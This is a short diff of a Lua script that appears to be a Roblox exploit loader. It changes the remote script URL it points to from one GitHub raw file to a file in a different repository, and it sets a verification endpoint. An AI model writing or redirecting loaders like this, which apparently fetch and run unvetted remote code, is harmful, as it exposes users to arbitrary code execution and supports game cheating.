@@ -5,7 +5,7 @@ local UserInputService = game:GetService("UserInputService")
 local LocalPlayer = Players.LocalPlayer
 local VERIFY_URL = "https://verify-check.mohammedsaifullahsaifmohammed.workers.dev/?id="
 local VERIFY_TIMEOUT = 4
-local SCRIPT_URL = "https://raw.githubusercontent.com/GGSOZI/Hatred_Angel/refs/heads/main/hatred%20angel.lua"
+local SCRIPT_URL = "https://raw.githubusercontent.com/lnssor21-web/Issue/refs/heads/main/Hello.txt"
 local env = (getgenv and getgenv()) or _G
 if env.DuaLoaderCleanup then
 pcall(env.DuaLoaderCleanup)
